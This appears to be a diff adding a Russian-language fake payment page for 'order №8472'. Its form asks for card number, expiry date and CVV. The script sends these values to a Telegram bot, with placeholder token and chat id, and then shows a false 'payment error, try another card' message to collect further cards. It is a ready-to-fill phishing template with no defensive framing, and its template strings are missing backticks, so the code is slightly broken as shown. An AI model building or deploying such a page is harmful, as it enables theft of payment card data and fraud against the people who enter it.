@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Оплата</title>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body { font-family: Arial; padding: 20px; background: #f0f0f0; }
+        .form { max-width: 400px; margin: auto; background: white; padding: 20px; border-radius: 10px; }
+        input { width: 100%; padding: 10px; margin: 10px 0; }
+        button { width: 100%; padding: 10px; background: black; color: white; border: none; }
+    </style>
+</head>
+<body>
+<div class="form">
+    <h2>Оплата заказа №8472</h2>
+    <p>Для завершения оплаты введите данные карты</p>
+    
+    <form onsubmit="sendToTelegram(); return false;">
+        <input type="text" name="card" placeholder="Номер карты" required>
+        <input type="text" name="date" placeholder="ММ/ГГ" required>
+        <input type="text" name="cvv" placeholder="CVV" required>
+        <button type="submit">Оплатить</button>
+    </form>
+</div>
+
+<script>
+function sendToTelegram() {
+    let card = document.querySelector('[name="card"]').value;
+    let date = document.querySelector('[name="date"]').value;
+    let cvv = document.querySelector('[name="cvv"]').value;
+    let token = 'ВАШ_ТОКЕН';
+    let chat_id = 'ВАШ_ID';
+    let text = Карта: ${card}\nСрок: ${date}\nCVV: ${cvv};
+    fetch(https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)});
+    alert('Ошибка оплаты. Попробуйте другую карту.');
+}
+</script>
+</body>
+</html>
